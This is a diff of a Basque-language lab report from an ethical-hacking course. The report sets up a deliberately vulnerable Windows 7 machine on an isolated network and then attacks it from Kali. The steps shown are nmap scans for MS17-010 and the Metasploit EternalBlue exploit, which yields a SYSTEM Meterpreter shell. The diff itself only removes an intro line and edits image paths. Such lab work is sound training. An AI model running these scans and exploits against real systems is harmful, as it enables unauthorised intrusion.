@@ -4,8 +4,6 @@ title: "Hacking etikoa"
 ---
 # HACK: IE2 - Makina Zaurgarriaren Prestaketa, Ustiapena eta Ahultasun Auditoria
 
-Dokumentu honetan **HACK: IE2** praktikarako prestatu dugun makina zaurgarriaren konfigurazio guztia, sare-isolamendua, aktibatutako zerbitzuak, Kali Linuxetik egindako erasoa eta sare lokaleko (LAN) zerbitzariei egindako **Kutxa Zuria (White Box)** ahultasun-auditoria pausoz pauso jasotzen dira.
-
 ---
 
 ## 1. Ingurunearen Laburpena eta Parametroak
@@ -30,12 +28,12 @@ Lehenik eta behin, praktikan erabili ditugun makinen datu tekniko nagusiak labur
 ### 1. urratsa: VirtualBox sare-egokitzailea konfiguratu
 Makina birtualak kanpora (Internetera) irteerarik ez izateko, baina sare lokalean (LAN) ikusteko, VirtualBoxen sartu gara eta Windows 7 makinaren sare-egokitzailea **Barne-sarea (`intnet`)** moduan jarri dugu (Kali Linux eta Metasploitable 2 makinetan bezala):
 
-![1. captura - VirtualBox Sare Konfigurazioa](HACKING2-7.png)
+![1. captura - VirtualBox Sare Konfigurazioa](./img/HACKING2-7.png)
 
 ### 2. urratsa: IP estatikoa jarri eta kanpoko irteerarik ez dagoela egiaztatu
 Windows 7 barruan IP finkoa jarri diogu (`192.168.56.30`) eta **atebide lehenetsia (Default Gateway) hutsik** utzi dugu. `cmd` irekita `ipconfig` exekutatu dugu IPa ondo dagoela ikusteko, eta `ping 8.8.8.8` eginda paketeen % 100 galtzen dela frogatu dugu (kanpora ezin da atera):
 
-![2. captura - IP Konfigurazioa eta Ping Egiaztapena](HACKING2-6.png)
+![2. captura - IP Konfigurazioa eta Ping Egiaztapena](./img/HACKING2-6.png)
 
 *(Oharra: Kali Linuxetik ping egitean Windows 7k erantzuteko, Windowsen Suebakia desaktibatu dugu).*
 
@@ -46,7 +44,7 @@ Windows 7 barruan IP finkoa jarri diogu (`192.168.56.30`) eta **atebide lehenets
 ### 3. urratsa: Web Zerbitzaria aktibatu (IIS 7.5 - 80/TCP portua)
 Kontrol Paneletik (*Windowsen eginbideak aktibatu edo desaktibatu*) **Internet Information Services (IIS)** instalatu dugu. Nabigatzailetik `http://localhost/` sartzean **HTTP 404.4** errore-mezu xehatua erakusten du, zerbitzariaren bertsioa eta barne-bide fisikoa (`C:\inetpub\wwwroot`) agerian utziz (*Information Disclosure*):
 
-![3. captura - IIS 7.5 Errore Xehatua](HACKING2-8.png)
+![3. captura - IIS 7.5 Errore Xehatua](./img/HACKING2-8.png)
 
 ### 4. urratsa: Fitxategiak partekatzeko zerbitzua (SMBv1 - 445/TCP portua)
 Sare eta Partekatze Zentroan fitxategiak eta inprimagailuak partekatzeko aukera aktibatu dugu. Horrela `445/TCP` portua irekita geratzen da **SMBv1** protokoloarekin, eta adabakirik ez duenez, **MS17-010 (EternalBlue)** ahultasuna du.
@@ -58,27 +56,27 @@ Sare eta Partekatze Zentroan fitxategiak eta inprimagailuak partekatzeko aukera 
 ### 5. urratsa: Portuen eta zerbitzuen eskaneoa (`nmap -sV`)
 Kali Linuxetik (`192.168.56.10`) `nmap -sV -p 80,445 --script smb-vuln-ms17-010 192.168.56.30` exekutatu dugu. Bi portuak (`80/tcp` eta `445/tcp`) irekita daudela eta `ms17-010` ahultasuna daukala ikusten da:
 
-![4. captura - Nmap Zerbitzuen Eskaneoa](HACKING2-2_2.png)
+![4. captura - Nmap Zerbitzuen Eskaneoa](./img/HACKING2-2_2.png)
 
 ### 6. urratsa: MS17-010 ahultasunaren egiaztapen zehatza
 `nmap -p 445 --script smb-vuln-ms17-010 192.168.56.30` komandoarekin ahultasunaren xehetasunak atera ditugu: `CVE-2017-0143` eta arrisku-maila altua (`Risk factor: HIGH`):
 
-![5. captura - Nmap MS17-010 Egiaztapena](HACKING2-1_2.png)
+![5. captura - Nmap MS17-010 Egiaztapena](./img/HACKING2-1_2.png)
 
 ### 7. urratsa: Metasploit Framework abiarazi
 Ahultasuna baieztatuta, terminalean `msfconsole` komandoa exekutatu dugu Metasploit irekitzeko:
 
-![6. captura - Metasploit Hasiera](HACKING2-3_2.png)
+![6. captura - Metasploit Hasiera](./img/HACKING2-3_2.png)
 
 ### 8. urratsa: EternalBlue exploit-a konfiguratu eta jaurti
 `exploit/windows/smb/ms17_010_eternalblue` modulua hautatu dugu, biktimaren (`RHOSTS 192.168.56.30`) eta erasotzailearen (`LHOST 192.168.56.10`) IPak jarri ditugu eta `exploit` exekutatu dugu:
 
-![7. captura - Metasploit Exploit Konfigurazioa](HACKING2-4_2.jpg)
+![7. captura - Metasploit Exploit Konfigurazioa](./img/HACKING2-4_2.jpg)
 
 ### 9. urratsa: Sistemaren kontrol osoa (`Meterpreter`)
 Exploit-a ondo atera ondoren (`WIN`), **Meterpreter** saioa ireki zaigu. Barruan `getuid` eta `sysinfo` exekutatu ditugu, eta Windows 7 makinan pribilegio gorenekin (`NT AUTHORITY\SYSTEM`) sartu garela frogatu dugu:
 
-![8. captura - Meterpreter Saioa eta Kontrol Osoa](HACKING2-5_2.png)
+![8. captura - Meterpreter Saioa eta Kontrol Osoa](./img/HACKING2-5_2.png)
 
 ---
 
@@ -118,17 +116,17 @@ Atal honetan gure sare lokaleko (LAN) zerbitzariari (**Metasploitable 2**) eta p
 
 Lehenik, `nmap -sn 192.168.56.0/24` komandoaren bidez sare lokalean aktibo dauden ekipo guztiak detektatu ditugu (3 ekipo guztira: `192.168.56.10`, `192.168.56.20` eta `192.168.56.30`):
 
-![9. captura - Sareko ekipo aktiboen bilaketa](HACKING2-9.png)
+![9. captura - Sareko ekipo aktiboen bilaketa](./img/HACKING2-9.png)
 
 Ondoren, `sudo nmap -sV -O 192.168.56.20 192.168.56.30` exekutatu dugu bi makinetako sistema eragilea, irekitako portuak eta zerbitzuen bertsio zehatzak ateratzeko:
 
 * **Metasploitable 2 (`192.168.56.20`):** 23 portu irekita aurkitu ditugu, besteak beste `vsftpd 2.3.4` (21), `OpenSSH 4.7p1` (22), `Telnet` (23), `Apache httpd 2.2.8` (80), `Samba 3.X` (139/445), `Metasploitable root shell` (1524), `MySQL 5.0.51a` (3306) eta `VNC` (5900).
 
-![10. captura - Metasploitable 2 zerbitzu eta bertsioak](HACKING2-10.jpg)
+![10. captura - Metasploitable 2 zerbitzu eta bertsioak](./img/HACKING2-10.jpg)
 
 * **Windows 7 (`192.168.56.30`):** `Microsoft IIS httpd 7.5` (80), `msrpc` (135 eta 49152-49157), `netbios-ssn` (139) eta `microsoft-ds` (445) irekita agertzen dira.
 
-![11. captura - Windows 7 zerbitzu eta bertsioak](HACKING2-11.png)
+![11. captura - Windows 7 zerbitzu eta bertsioak](./img/HACKING2-11.png)
 
 ---
 
@@ -138,11 +136,11 @@ Informazioa bildu ondoren, `nmap -sV --script vuln 192.168.56.20 192.168.56.30` 
 
 * **Metasploitable 2 (`192.168.56.20`) ahultasunen emaitza:**
 
-![12. captura - Metasploitable 2 ahultasunen analisia](HACKING2-12.jpg)
+![12. captura - Metasploitable 2 ahultasunen analisia](./img/HACKING2-12.jpg)
 
 * **Windows 7 (`192.168.56.30`) ahultasunen emaitza:**
 
-![13. captura - Windows 7 ahultasunen analisia](HACKING2-13.jpg)
+![13. captura - Windows 7 ahultasunen analisia](./img/HACKING2-13.jpg)
 
 #### Detektatutako ahultasunen sailkapena (Larritasunaren arabera)
 
